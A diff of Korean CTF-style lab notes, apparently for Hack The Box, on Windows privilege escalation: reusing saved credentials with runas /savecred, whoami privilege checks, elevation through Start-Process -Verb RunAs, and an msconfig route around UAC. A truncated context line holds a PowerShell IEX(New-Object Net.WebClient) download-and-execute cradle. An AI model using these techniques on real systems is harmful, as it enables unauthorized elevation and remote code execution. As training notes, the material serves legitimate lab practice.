@@ -49,40 +49,47 @@ runas /savecred /user:Administrator "powershell -c IEX(New-Object Net.WebClient)
 :: 도메인 계정으로 실행
 runas /savecred /user:<도메인>\Administrator "cmd.exe"  # ← 수정
 ```
-## runas 이후 관리자 CMD 열기
+### runas로 연 CMD에서 권한 확인 및 새 창 실행
 
-`runas /savecred`는 저장된 자격 증명으로 다른 계정의 CMD를 연다. 새 계정이 관리자 그룹에 속하더라도 UAC 때문에 현재 CMD의 관리자 권한이 제한될 수 있다.
+저장된 자격증명으로 다른 계정의 CMD를 연 뒤, 새 창에서 계정과 권한을 확인한다.
 
 ```cmd
 runas /savecred /user:<컴퓨터이름>\<사용자이름> cmd
 ```
 
-새 CMD에서 계정과 관리자 그룹 상태를 확인한다.
-
 ```cmd
 whoami
 whoami /groups
 whoami /priv | findstr /i SeDebugPrivilege
 ```
 
-`BUILTIN\Administrators`가 `Group used for deny only`로 표시되면 현재 CMD는 관리자 권한으로 실행된 창이 아니다. 해당 계정이 관리자 그룹에 속한 HTB 실습 환경에서는 다음 방법으로 관리자 CMD를 열 수 있다.
+`runas /savecred`는 실행 계정을 바꾸지만 관리자 권한을 자동으로 적용하지 않는다. `BUILTIN\Administrators`가 `Group used for deny only`로 표시되면 현재 CMD는 UAC로 제한된 상태다.
+
+현재 CMD와 **같은 권한의 일반 PowerShell**을 새 창으로 연다.
+
+```cmd
+start powershell.exe
+```
+
+**관리자 CMD**를 요청한다. UAC 확인 창이 나타날 수 있다.
+
+```cmd
+powershell.exe -NoProfile -Command "Start-Process cmd.exe -Verb RunAs"
+```
+
+**관리자 PowerShell**을 요청한다. UAC 확인 창이 나타날 수 있다.
+
+```cmd
+powershell.exe -NoProfile -Command "Start-Process powershell.exe -Verb RunAs"
+```
+
+관리자 그룹 계정의 CMD가 UAC로 제한된 환경에서는 `msconfig`를 실행한 뒤 **Tools → Command Prompt → Launch**로 새 CMD를 열 수 있다.
 
 ```cmd
 msconfig
 ```
 
-**Tools → Command Prompt → Launch**를 눌러 새 CMD를 연 다음 다시 확인한다.
-
-```cmd
-whoami
-whoami /groups
-whoami /priv | findstr /i SeDebugPrivilege
-```
-
-관리자 그룹 자체에 속하지 않은 계정은 이 방법으로 관리자 권한을 얻을 수 없다.
-
----
----
+새 CMD에서 `whoami /groups`와 `whoami /priv`로 실제 권한을 다시 확인한다. `msconfig` 방법의 성공 여부는 계정의 관리자 그룹 소속과 Windows의 UAC 설정에 따라 달라진다.
 
 ## root.txt / flag 직접 읽기
 
